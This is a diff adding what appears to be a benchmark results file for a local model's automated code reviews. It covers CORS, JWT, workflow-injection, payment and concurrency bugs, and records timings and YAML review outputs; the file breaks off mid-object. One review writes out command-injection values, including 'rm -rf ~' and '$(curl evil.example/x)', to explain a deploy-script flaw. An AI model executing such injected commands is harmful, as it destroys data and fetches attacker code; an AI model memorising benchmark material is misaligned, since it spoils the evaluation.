@@ -1,0 +1,325 @@
+{
+ "label": "hard/llamacpp__inkling-2-mini-ud-q4kxl",
+ "model": "local",
+ "extra": {},
+ "cases": {
+  "cache-invalidation-bulk-path": {
+   "seconds": 124.1,
+   "first_token_seconds": 2.67,
+   "prompt_tokens": 5335,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2001.6,
+   "decode_tok_s": 67.5,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 22590
+  },
+  "clean-ci-quoted-shell": {
+   "seconds": 122.85,
+   "first_token_seconds": 1.43,
+   "prompt_tokens": 4239,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2972.8,
+   "decode_tok_s": 67.5,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 24438
+  },
+  "clean-cors-url-parse": {
+   "seconds": 123.81,
+   "first_token_seconds": 1.85,
+   "prompt_tokens": 5146,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2777.8,
+   "decode_tok_s": 67.2,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 22798
+  },
+  "clean-money-integer-cents": {
+   "seconds": 125.45,
+   "first_token_seconds": 2.57,
+   "prompt_tokens": 6489,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2523.1,
+   "decode_tok_s": 66.7,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 21152
+  },
+  "clean-python-list-materialised": {
+   "seconds": 124.66,
+   "first_token_seconds": 1.67,
+   "prompt_tokens": 4615,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2758.0,
+   "decode_tok_s": 66.6,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 23198
+  },
+  "clean-rn-hooks-refactor": {
+   "seconds": 125.39,
+   "first_token_seconds": 2.67,
+   "prompt_tokens": 6703,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2513.8,
+   "decode_tok_s": 66.8,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 26163
+  },
+  "clean-sort-whitelist": {
+   "seconds": 123.58,
+   "first_token_seconds": 1.92,
+   "prompt_tokens": 5304,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2767.7,
+   "decode_tok_s": 67.3,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 22177
+  },
+  "clean-ssrf-guarded-webhook": {
+   "seconds": 129.01,
+   "first_token_seconds": 3.54,
+   "prompt_tokens": 8496,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2403.1,
+   "decode_tok_s": 65.3,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 20513
+  },
+  "clean-upsert-membership": {
+   "seconds": 54.22,
+   "first_token_seconds": 1.91,
+   "prompt_tokens": 5218,
+   "completion_tokens": 3504,
+   "prefill_tok_s": 2736.9,
+   "decode_tok_s": 67.0,
+   "finish": "stop",
+   "content": "review:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/db/migrations/0021_memberships_unique.ts\n      issue_header: |\n        Unique index migration can fail on existing duplicates\n      issue_content: |\n        `CREATE UNIQUE INDEX` will abort the migration if any (org_id, user_id) rows already exist in `memberships`, which is plausible for a production table that has no unique constraint today. The `IF NOT EXISTS` clause does not help: it only skips creation when the index already exists, not when duplicates exist. The migration should either deduplicate/validate first or fail with a clear, actionable error so the deploy is not blocked by an opaque constraint violation.\n      start_line: 4\n      end_line: 4\n      existing_code: |\n        await db.query('CREATE UNIQUE INDEX IF NOT EXISTS memberships_org_user_key ON memberships (org_id, user_id)')\n      improved_code: |\n        const { rows } = await db.query('SELECT org_id, user_id, count(*)::int AS n FROM memberships GROUP BY org_id, user_id HAVING count(*) > 1')\n        if (rows.length > 0) {\n          throw new Error(`cannot create unique index: ${rows.length} duplicate (org_id, user_id) rows`)\n        }\n        await db.query('CREATE UNIQUE INDEX IF NOT EXISTS memberships_org_user_key ON memberships (org_id, user_id)')\n  security_concerns: |\n    No",
+   "reasoning_chars": 11414
+  },
+  "cors-regex-unanchored": {
+   "seconds": 42.05,
+   "first_token_seconds": 1.78,
+   "prompt_tokens": 4925,
+   "completion_tokens": 2695,
+   "prefill_tok_s": 2771.8,
+   "decode_tok_s": 66.9,
+   "finish": "stop",
+   "content": "review:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/http/cors.ts\n      issue_header: |\n        Unanchored origin regex\n      issue_content: |\n        ORIGIN_PATTERN is not anchored at the end, so any origin starting with an allowed prefix passes. For example 'https://example.com.evil.com' and 'https://example.com@evil.com' both match, and since the middleware reflects the origin with Access-Control-Allow-Credentials: true, a foreign site can make credentialed cross-origin requests. Anchor the pattern and require the host to end at example.com.\n      start_line: 5\n      end_line: 5\n      existing_code: |\n        const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)?example\\.com/\n      improved_code: |\n        const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)*example\\.com$/\n    - relevant_file: |\n        src/http/cors.ts\n      issue_header: |\n        Dev origins honored in production\n      issue_content: |\n        isAllowedOrigin checks config.devOrigins unconditionally, so if CORS_DEV_ORIGINS is set (e.g. 'http://localhost:5173') it is honored even when NODE_ENV=production, reflecting localhost origins with credentials. Gate the dev-origin check on the environment.\n      start_line: 9\n      end_line: 14\n      existing_code: |\n        export function isAllowedOrigin(origin: string): boolean {\n          if (config.devOrigins.includes(origin)) {\n            return true\n          }\n          return ORIGIN_PATTERN.test(origin)\n        }\n      improved_code: |\n        export function isAllowedOrigin(origin: string): boolean {\n          if (config.env !== 'production' && config.devOrigins.includes(origin)) {\n            return true\n          }\n          return ORIGIN_PATTERN.test(origin)\n        }\n    - relevant_file: |\n        src/config.ts\n      issue_header: |\n        Invalid CORS_MAX_AGE yields NaN\n      issue_content: |\n        Number(process.env.CORS_MAX_AGE ?? 600) produces NaN for a non-numeric value, and String(NaN) is then sent as the Access-Control-Max-Age header, producing a malformed preflight response. Fall back to the default when the parsed value is not a finite positive number.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        corsMaxAgeSeconds: Number(process.env.CORS_MAX_AGE ?? 600),\n      improved_code: |\n        corsMaxAgeSeconds: Number(process.env.CORS_MAX_AGE ?? 600) || 600,\n  security_concerns: |\n    Origin allowlist bypass: the unanchored ORIGIN_PATTERN in src/http/cors.ts lets origins such as 'https://example.com.evil.com' or 'https://example.com@evil.com' pass the check, and the middleware reflects the origin together with Access-Control-Allow-Credentials: true, enabling credentialed cross-origin requests from attacker-controlled sites. Additionally, dev origins from CORS_DEV_ORIGINS are honored in production. Both should be fixed before merge.",
+   "reasoning_chars": 5375
+  },
+  "cursor-equal-timestamps": {
+   "seconds": 65.3,
+   "first_token_seconds": 1.72,
+   "prompt_tokens": 4874,
+   "completion_tokens": 4177,
+   "prefill_tok_s": 2836.5,
+   "decode_tok_s": 65.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/feed/repository.ts\n      issue_header: |\n        Timestamp-only keyset pagination\n      issue_content: |\n        The cursor encodes only `created_at`, and the next-page filter is `created_at < $2`. Any rows sharing the same `created_at` as the cursor (or as each other) are silently skipped or duplicated across pages, because the `id DESC` tiebreaker in ORDER BY is never part of the filter. This is not hypothetical: `importActivities` stamps every imported row with a single `importedAt`, so a feed paged over imported data will drop rows. The new test only covers rows spread 1 second apart, so it does not catch this. The cursor should carry the `id` (or a composite key) and the filter should be `(created_at, id) < ($2, $3)`.\n      start_line: 24\n      end_line: 27\n    - relevant_file: |\n        src/feed/import.ts\n      issue_header: |\n        Shared created_at for all imported rows\n      issue_content: |\n        All rows in a chunk (and across chunks) are stamped with one `importedAt` captured once per call, instead of a per-row timestamp like the old `now()`. This collapses the feed's ordering/pagination granularity for imported data and directly triggers the timestamp-only cursor bug above. Use `now()` (or a per-row timestamp) in the INSERT instead of a fixed `importedAt`.\n      start_line: 9\n      end_line: 9\n    - relevant_file: |\n        src/feed/routes.ts\n      issue_header: |\n        Cursor from last item of page\n      issue_content: |\n        `nextCursor` is derived from `items[items.length - 1].createdAt`, i.e. the last row of the returned page, which is correct only when the cursor is a strict keyset. Because the filter is `created_at < cursor`, rows with the same timestamp as that last item are skipped on the next page. This is the same root cause as the repository issue but is where the cursor value is produced; the fix must be applied consistently in both places.\n      start_line: 20\n      end_line: 20\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 11919
+  },
+  "dst-day-boundary": {
+   "seconds": 130.33,
+   "first_token_seconds": 2.7,
+   "prompt_tokens": 5791,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2142.4,
+   "decode_tok_s": 64.2,
+   "finish": "length",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/reports/usage.ts\n      issue_header: |\n        DST-unsafe bucket advance\n      issue_content: |\n        dayBuckets advances the cursor by a fixed 24 hours instead of to the next local midnight. Across a DST transition the local day is 23 or 25 hours, so after the transition the bucket start/end instants and the day label (localDateKey of a misaligned start) are wrong, and units get attributed to the wrong local day. The added tests only cover winter dates, so this is not caught.\n      start_line: 36\n      end_line: 41\n      existing_code: |\n        let cursor = startOfLocalDay(from, timeZone)\n        while (cursor < to) {\n          const start = cursor\n          cursor = new Date(cursor.getTime() + 24 * 60 * 60 * 1000)\n          buckets.push({ day: localDateKey(start, timeZone), start, end: cursor, units: 0 })\n        }\n      improved_code: |\n        let cursor = startOfLocalDay(from, timeZone)\n        while (cursor < to) {\n          const start = cursor\n          cursor = startOfLocalDay(new Date(cursor.getTime() + 24 * 60 * 60 * 1000), timeZone)\n          buckets.push({ day: localDateKey(start, timeZone), start, end: cursor, units: 0 })\n        }\n    - relevant_file: |\n        src/reports/usage.ts\n      issue_header: |\n        Query range exceeds requested `to`\n      issue_content: |\n        dailyUsage builds the query range from buckets[0].start to buckets[last].end",
+   "reasoning_chars": 23665
+  },
+  "email-case-uniqueness": {
+   "seconds": 124.85,
+   "first_token_seconds": 2.21,
+   "prompt_tokens": 5646,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2553.7,
+   "decode_tok_s": 66.8,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 28938
+  },
+  "gha-github-script-injection": {
+   "seconds": 66.65,
+   "first_token_seconds": 1.43,
+   "prompt_tokens": 4076,
+   "completion_tokens": 4370,
+   "prefill_tok_s": 2842.2,
+   "decode_tok_s": 67.0,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        .github/workflows/pr-triage.yml\n      issue_header: |\n        Script injection via PR title\n      issue_content: |\n        The PR title is interpolated directly into the github-script source with \"${{ github.event.pull_request.title }}\". PR titles are attacker-controlled (anyone can open a PR), so a title containing a double quote or template syntax can break out of the string literal and execute arbitrary code in the workflow with pull-requests: write and contents: read. Use an env var instead and read it via process.env.\n      start_line: 41\n      end_line: 41\n      existing_code: |\n            const title = \"${{ github.event.pull_request.title }}\"\n      improved_code: |\n            const title = process.env.TITLE\n    - relevant_file: |\n        .github/workflows/pr-triage.yml\n      issue_header: |\n        sync-labels strips manual labels\n      issue_content: |\n        sync-labels: true makes the labeler remove any label not matched by the labeler.yml rules. This includes labels added by the title step (type:*, breaking) on prior runs and any manually applied labels (e.g. needs-review, bug). On the next synchronize event the labeler removes them before the title step re-adds its own, and if the title step fails the labels are lost. Consider dropping sync-labels or scoping it.\n      start_line: 34\n      end_line: 34\n    - relevant_file: |\n        .github/workflows/pr-triage.yml\n      issue_header: |\n        Unsafe arithmetic on empty values\n      issue_content: |\n        \"$((ADDITIONS + DELETIONS))\" fails with a bash syntax error if additions/deletions are empty (e.g. unexpected event payloads), failing the step. Default them, e.g. \"$(( ${ADDITIONS:-0} + ${DELETIONS:-0} ))\".\n      start_line: 67\n      end_line: 67\n      existing_code: |\n          echo \"type: $KIND, changed lines: $((ADDITIONS + DELETIONS))\" >> \"$GITHUB_STEP_SUMMARY\"\n      improved_code: |\n          echo \"type: $KIND, changed lines: $(( ${ADDITIONS:-0} + ${DELETIONS:-0} ))\" >> \"$GITHUB_STEP_SUMMARY\"\n  security_concerns: |\n    Script injection: the \"Label by title\" step interpolates the attacker-controlled PR title directly into the github-script source (\"${{ github.event.pull_request.title }}\"). A crafted title can break out of the string literal and run arbitrary code in the workflow with pull-requests: write and contents: read permissions. Pass the title via an env var (e.g. env: TITLE: ${{ github.event.pull_request.title }}) and read it with process.env.TITLE instead.\n```",
+   "reasoning_chars": 11804
+  },
+  "jwt-aud-includes-substring": {
+   "seconds": 68.36,
+   "first_token_seconds": 1.63,
+   "prompt_tokens": 4771,
+   "completion_tokens": 4537,
+   "prefill_tok_s": 2929.7,
+   "decode_tok_s": 68.0,
+   "finish": "stop",
+   "content": "review:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/auth/verify.ts\n      issue_header: |\n        Audience substring match\n      issue_content: |\n        When `payload.aud` is a string, `.includes()` does substring matching, so a token issued for `billing-api-evil` (or `xbilling-api`) passes the audience check and is accepted as valid for this service. The check must compare the string exactly (or only use `.includes` for arrays).\n      start_line: 31\n      end_line: 31\n      existing_code: |\n        if (!payload.aud?.includes(config.auth.audience)) {\n      improved_code: |\n        const aud = payload.aud\n        const audMatches = Array.isArray(aud) ? aud.includes(config.auth.audience) : aud === config.auth.audience\n        if (!audMatches) {\n    - relevant_file: |\n        src/auth/verify.ts\n      issue_header: |\n        Mislabeled token errors\n      issue_content: |\n        Every non-expired `jwt.verify` failure (malformed token, bad algorithm, not-yet-valid, etc.) is mapped to `invalid_signature`, so the `malformed` code is never used for genuinely malformed tokens and clients/logs get a misleading reason. `JsonWebTokenError` (the base class for malformed/invalid-algorithm errors) should be mapped to `malformed`.\n      start_line: 10\n      end_line: 15\n      existing_code: |\n        } catch (error) {\n          if (error instanceof jwt.TokenExpiredError) {\n            throw new TokenError('expired', 'token expired')\n          }\n          throw new TokenError('invalid_signature', 'token could not be verified')\n        }\n      improved_code: |\n        } catch (error) {\n          if (error instanceof jwt.TokenExpiredError) {\n            throw new TokenError('expired', 'token expired')\n          }\n          if (error instanceof jwt.JsonWebTokenError) {\n            throw new TokenError('malformed', 'token could not be verified')\n          }\n          throw new TokenError('invalid_signature', 'token could not be verified')\n        }\n    - relevant_file: |\n        src/auth/middleware.ts\n      issue_header: |\n        Required req.user type\n      issue_content: |\n        The module augmentation declares `user: AuthUser` as required on `Request`, so TypeScript believes `req.user` is always set. Routes not behind `requireAuth` (or mounted after it) will read `req.user.id`/`.scopes` at runtime and crash with `undefined` while the type checker stays silent. Make it optional (`user?: AuthUser`) so callers must handle the missing case.\n      start_line: 7\n      end_line: 11\n      existing_code: |\n        declare module 'express-serve-static-core' {\n          interface Request {\n            user: AuthUser\n          }\n        }\n      improved_code: |\n        declare module 'express-serve-static-core' {\n          interface Request {\n            user?: AuthUser\n          }\n        }\n  security_concerns: |\n    Audience check bypass: `payload.aud?.includes(config.auth.audience)` performs substring matching when `aud` is a string, so a token issued for a different service whose audience string contains this service's audience (e.g. `billing-api-evil`) is accepted. This is an authorization issue for any token signed by the trusted issuer. Fix by exact-matching string audiences.",
+   "reasoning_chars": 12530
+  },
+  "money-cents-float": {
+   "seconds": 62.95,
+   "first_token_seconds": 1.69,
+   "prompt_tokens": 4824,
+   "completion_tokens": 4165,
+   "prefill_tok_s": 2862.1,
+   "decode_tok_s": 68.0,
+   "finish": "stop",
+   "content": "review:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/invoicing/totals.ts\n      issue_header: |\n        Float floor drops a cent\n      issue_content: |\n        `toCents` computes `Math.floor(parseFloat(String(amount)) * 100)`. For typical decimal prices the product is slightly below the integer (e.g. 19.99 * 100 = 1998.999...), so floor yields 1998 instead of 1999. The added tests only use exactly-representable values (10.00, 5.50, 2.5), so this slips through. This undercharges customers and makes per-line and total amounts inconsistent.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        return Math.floor(parseFloat(String(amount)) * 100)\n      improved_code: |\n        return Math.round(parseFloat(String(amount)) * 100)\n    - relevant_file: |\n        src/invoicing/totals.ts\n      issue_header: |\n        Line totals disagree with net\n      issue_content: |\n        Each line is floored individually (`lineTotal`) while `netCents` is floored from the raw sum, so `lines.reduce(netCents)` can differ from `netCents`. Example: two items at 9.99 each give lines of 998 + 998 = 1996, but net = 19.98 -> netCents 1997. Any consumer summing `lines` (e.g. `describeLines`) will not reconcile with the invoice total.\n      start_line: 13\n      end_line: 27\n      existing_code: |\n        const lines = invoice.items.map(lineTotal)\n        const net = sumNet(invoice.items)\n        const gross = net * VAT_MULTIPLIER\n        const netCents = toCents(net)\n        const grossCents = toCents(gross)\n        return { lines, netCents, taxCents: grossCents - netCents, grossCents }\n      improved_code: |\n        const lines = invoice.items.map(lineTotal)\n        const netCents = lines.reduce((sum, line) => sum + line.netCents, 0)\n        const grossCents = Math.round(netCents * VAT_MULTIPLIER)\n        return { lines, netCents, taxCents: grossCents - netCents, grossCents }\n    - relevant_file: |\n        src/invoicing/charge.ts\n      issue_header: |\n        Amount now systematically undercharged\n      issue_content: |\n        The previous code used `Math.round(totals.gross * 100)`; the new code charges `totals.grossCents`, which is floored (and, due to the `toCents` float bug, often one cent lower still). For a 12.20 gross this charges 1219 or 1220 instead of 1220, and for larger invoices the systematic undercharge grows. Fixing `toCents` to round (and deriving `grossCents` from rounded net) resolves this.\n      start_line: 9\n      end_line: 13\n  security_concerns: |\n    No",
+   "reasoning_chars": 9362
+  },
+  "non-idempotent-payment-retry": {
+   "seconds": 123.8,
+   "first_token_seconds": 2.13,
+   "prompt_tokens": 5639,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2645.1,
+   "decode_tok_s": 67.3,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 22638
+  },
+  "order-by-injection": {
+   "seconds": 122.64,
+   "first_token_seconds": 1.93,
+   "prompt_tokens": 5338,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2762.0,
+   "decode_tok_s": 67.9,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 24318
+  },
+  "promise-all-partial-failure": {
+   "seconds": 52.75,
+   "first_token_seconds": 1.86,
+   "prompt_tokens": 5113,
+   "completion_tokens": 3493,
+   "prefill_tok_s": 2749.7,
+   "decode_tok_s": 68.6,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/checkout/checkout.ts\n      issue_header: |\n        Parallel side effects\n      issue_content: |\n        reserveStock, chargeCustomer and createShipment now run concurrently via Promise.all. Promise.all rejects on the first failure but does not cancel the other promises, so if reserveStock rejects (out of stock), chargeCustomer and createShipment can still complete — the customer is charged and a shipment is created for an order that failed reservation. Likewise, if chargeCustomer rejects, createShipment may still run. This reverses the previous sequential ordering where stock was reserved before payment/shipping.\n      start_line: 19\n      end_line: 23\n      existing_code: |\n        const [, payment, shipment] = await Promise.all([\n          reserveStock(order.id, order.lines),\n          chargeCustomer(order),\n          createShipment(order),\n        ])\n      improved_code: |\n        await reserveStock(order.id, order.lines)\n        const payment = await chargeCustomer(order)\n        const shipment = await createShipment(order)\n    - relevant_file: |\n        src/checkout/checkout.ts\n      issue_header: |\n        Missing refund\n      issue_content: |\n        The previous code refunded the payment when createShipment failed; the refundPayment import and call were removed. Now if chargeCustomer succeeds but createShipment (or orders.markPaid) fails, the customer is charged with no refund and no compensation, and the catch only releases stock and rethrows CheckoutError.\n      start_line: 27\n      end_line: 31\n    - relevant_file: |\n        src/checkout/checkout.ts\n      issue_header: |\n        Unconditional releaseStock\n      issue_content: |\n        releaseStock is called in the catch even when reserveStock itself failed (no reservation exists), and also when orders.markPaid throws after a shipment was created — releasing stock for an already-shipped order. If releaseStock throws, it masks the original CheckoutError and the route falls through to next(error) instead of returning 409/402.\n      start_line: 30\n      end_line: 31\n    - relevant_file: |\n        test/checkout/checkout.test.ts\n      issue_header: |\n        Double checkout call\n      issue_content: |\n        The out-of-stock test calls checkout(order) twice (once in the rejects assertion and again to capture the error), doubling reserveStock/releaseStock/markPaid side effects and making the assertions less reliable. Capture the error once and assert on it.\n      start_line: 42\n      end_line: 43\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 10375
+  },
+  "python-generator-twice": {
+   "seconds": 40.94,
+   "first_token_seconds": 1.72,
+   "prompt_tokens": 4891,
+   "completion_tokens": 2734,
+   "prefill_tok_s": 2851.5,
+   "decode_tok_s": 69.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        etl/export_orders.py\n      issue_header: |\n        Generator Exhausted\n      issue_content: |\n        export_rows() consumes `rows` with `sum(1 for _ in rows)` and then passes the same iterable to `writer.writerows(rows)`. In main(), `rows` is a generator (`(normalise(row) for row in read_rows(...))`), so by the time writerows runs it is exhausted and the output CSV contains only the header while the log reports the full count. The tests pass lists, so they do not catch this. Materialize the rows first.\n      start_line: 32\n      end_line: 37\n      existing_code: |\n        count = sum(1 for _ in rows)\n        log.info(\"writing %d rows to %s\", count, target)\n        with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n            writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n            writer.writeheader()\n            writer.writerows(rows)\n      improved_code: |\n        rows = list(rows)\n        count = len(rows)\n        log.info(\"writing %d rows to %s\", count, target)\n        with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n            writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n            writer.writeheader()\n            writer.writerows(rows)\n    - relevant_file: |\n        etl/normalise.py\n      issue_header: |\n        Z-Suffix Parsing\n      issue_content: |\n        parse_timestamp() relies on datetime.fromisoformat(), which does not accept a trailing \"Z\" suffix on Python < 3.11. If the dump contains UTC timestamps written as e.g. \"2026-03-01T10:00:00Z\", normalise() will raise ValueError and the whole export fails. Either normalize \"Z\" to \"+00:00\" before parsing or document/enforce the accepted format.\n      start_line: 17\n      end_line: 17\n      existing_code: |\n        stamp = datetime.fromisoformat(raw.strip())\n      improved_code: |\n        stamp = datetime.fromisoformat(raw.strip().replace(\"Z\", \"+00:00\"))\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 6188
+  },
+  "rn-stale-effect-deps": {
+   "seconds": 125.05,
+   "first_token_seconds": 2.46,
+   "prompt_tokens": 6297,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2557.5,
+   "decode_tok_s": 66.8,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 23800
+  },
+  "shell-rsync-quoted-flags": {
+   "seconds": 55.33,
+   "first_token_seconds": 1.17,
+   "prompt_tokens": 3722,
+   "completion_tokens": 3764,
+   "prefill_tok_s": 3179.2,
+   "decode_tok_s": 69.5,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        scripts/deploy.sh\n      issue_header: |\n        Broken rsync excludes\n      issue_content: |\n        The exclude patterns are stored in a string with embedded single quotes (`--exclude 'node_modules' ...`) and then expanded unquoted (`$EXCLUDES`). Word splitting passes the literal quotes to rsync, so the patterns become `'node_modules'`, `'.git'`, `'.env'` which match nothing. As a result `.env` (and `.git`, `node_modules`) are copied to the host, and because `--delete` is used, a host `.env` that exists only on the host (created by hand, per the docs) will be deleted if the local checkout has no `.env`. Use a bash array instead, e.g. `EXCLUDES=(--exclude node_modules --exclude .git --exclude .env)` and `rsync -az --delete \"${EXCLUDES[@]}\" ./ ...`.\n      start_line: 11\n      end_line: 30\n      existing_code: |\n        EXCLUDES=\"--exclude 'node_modules' --exclude '.git' --exclude '.env'\"\n      improved_code: |\n        EXCLUDES=(--exclude node_modules --exclude .git --exclude .env)\n    - relevant_file: |\n        scripts/deploy.sh\n      issue_header: |\n        Remote command injection via DEPLOY_PATH\n      issue_content: |\n        `restart()` builds the remote command as `\"cd '$DEPLOY_PATH' && npm ci ...\"`. `$DEPLOY_PATH` is expanded by the local shell inside double quotes, so a path containing a single quote or `$(...)`/backticks is interpreted by the remote shell. E.g. `-p \"x'; rm -rf ~; '\"` or `-p '$(curl evil.example/x)'` executes arbitrary commands on the host. Pass the path as a separate argument to ssh (e.g. `ssh \"$DEPLOY_HOST\" bash -s -- \"$DEPLOY_PATH\" <<'EOF' ... EOF`) or quote it safely with `printf '%q'`.\n      start_line: 35\n      end_line: 35\n      existing_code: |\n        ssh \"$DEPLOY_HOST\" \"cd '$DEPLOY_PATH' && npm ci --omit=dev && pm2 reload app\"\n      improved_code: |\n        ssh \"$DEPLOY_HOST\" \"cd $(printf '%q' \"$DEPLOY_PATH\") && npm ci --omit=dev && pm2 reload app\"\n    - relevant_file: |\n        scripts/healthcheck.sh\n      issue_header: |\n        Sleep after final failed attempt\n      issue_content: |\n        The loop sleeps `$DELAY` even after the last failed attempt, so a fully unhealthy host waits ATTEMPTS*DELAY plus curl time (10*3s = 30s of sleeps plus up to 5s per curl), contradicting the docs' \"up to 30 seconds\" and adding needless delay before the failure is reported. Skip the sleep on the final iteration.\n      start_line: 13\n      end_line: 20\n      existing_code: |\n        for ((i = 1; i <= ATTEMPTS; i++)); do\n          if curl --silent --fail --max-time 5 \"http://$HOST/health\" >/dev/null; then\n            log_info \"$HOST is healthy\"\n            exit 0\n          fi\n          log_warn \"attempt $i/$ATTEMPTS: $HOST not ready, retrying in ${DELAY}s\"\n          sleep \"$DELAY\"\n        done\n      improved_code: |\n        for ((i = 1; i <= ATTEMPTS; i++)); do\n          if curl --silent --fail --max-time 5 \"http://$HOST/health\" >/dev/null; then\n            log_info \"$HOST is healthy\"\n            exit 0\n          fi\n          if [[ $i -lt $ATTEMPTS ]]; then\n            log_warn \"attempt $i/$ATTEMPTS: $HOST not ready, retrying in ${DELAY}s\"\n            sleep \"$DELAY\"\n          fi\n        done\n  security_concerns: |\n    Sensitive information exposure: the broken `$EXCLUDES` expansion means `.env` is not excluded from the rsync upload, so local environment secrets can be copied to the remote host; combined with `--delete`, the host's hand-created `.env` can also be removed. Additionally, `DEPLOY_PATH` is interpolated into a remote shell command without safe quoting, allowing command execution on the host for paths containing quotes or command substitution.\n```",
+   "reasoning_chars": 7835
+  },
+  "ssrf-webhook-test": {
+   "seconds": 123.48,
+   "first_token_seconds": 2.87,
+   "prompt_tokens": 7370,
+   "completion_tokens": 8192,
+   "prefill_tok_s": 2571.1,
+   "decode_tok_s": 67.9,
+   "finish": "length",
+   "content": "",
+   "reasoning_chars": 23818
+  },
+  "toctou-seat-limit": {
+   "seconds": 50.74,
+   "first_token_seconds": 1.83,
+   "prompt_tokens": 5198,
+   "completion_tokens": 3379,
+   "prefill_tok_s": 2846.2,
+   "decode_tok_s": 69.1,
+   "finish": "stop",
+   "content": "review:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/invitations/accept.ts\n      issue_header: |\n        Race Condition\n      issue_content: |\n        The seat-limit check (countMembers) and the membership INSERT are not atomic. Two concurrent acceptInvitation calls for the same org can both pass the check and both insert, exceeding the plan limit. The check and insert should run inside a transaction (e.g., with the organization row locked FOR UPDATE) so the limit is enforced under concurrency.\n      start_line: 28\n      end_line: 40\n    - relevant_file: |\n        src/invitations/accept.ts\n      issue_header: |\n        Non-Atomic Writes\n      issue_content: |\n        The membership INSERT and markAccepted are separate statements with no transaction. If markAccepted fails (or the process crashes between them), the user is added as a member but the invitation stays pending; a retry then re-checks seats and inserts a duplicate membership row. Wrap both writes in one transaction.\n      start_line: 36\n      end_line: 41\n    - relevant_file: |\n        src/invitations/accept.ts\n      issue_header: |\n        Unguarded Org Lookup\n      issue_content: |\n        orgs[0] is dereferenced without checking it exists, and seatLimitFor(orgs[0].plan) can return undefined for a plan missing from SEAT_LIMITS (e.g., a new plan added to the DB but not the map). In that case seatsUsed >= undefined is false, so the limit is silently bypassed and the result carries seatLimit: undefined. Guard the missing org and the undefined limit.\n      start_line: 28\n      end_line: 29\n      existing_code: |\n        const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\n        const seatLimit = seatLimitFor(orgs[0].plan)\n      improved_code: |\n        const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\n        if (!orgs[0]) throw new InvitationError('invalid')\n        const seatLimit = seatLimitFor(orgs[0].plan)\n        if (seatLimit === undefined) throw new Error(`unknown plan: ${orgs[0].plan}`)\n    - relevant_file: |\n        src/invitations/accept.ts\n      issue_header: |\n        Duplicate Membership\n      issue_content: |\n        The new code inserts a membership row without checking whether userId is already a member of the org (e.g., a user with a second pending invitation, or a retry after a partial failure). This can create duplicate membership rows for the same org/user. Check for an existing membership before inserting (or rely on a unique constraint and handle the conflict).\n      start_line: 36\n      end_line: 40\n  security_concerns: |\n    No",
+   "reasoning_chars": 8954
+  }
+ },
+ "machine_before": {
+  "loadavg": [
+   "4.25",
+   "4.56",
+   "5.85"
+  ],
+  "mem_available_gb": 44.3,
+  "swap_used_gb": 18.8
+ },
+ "first_request_seconds": 0.66,
+ "speed": {
+  "seconds": 19.29,
+  "first_token_seconds": 11.84,
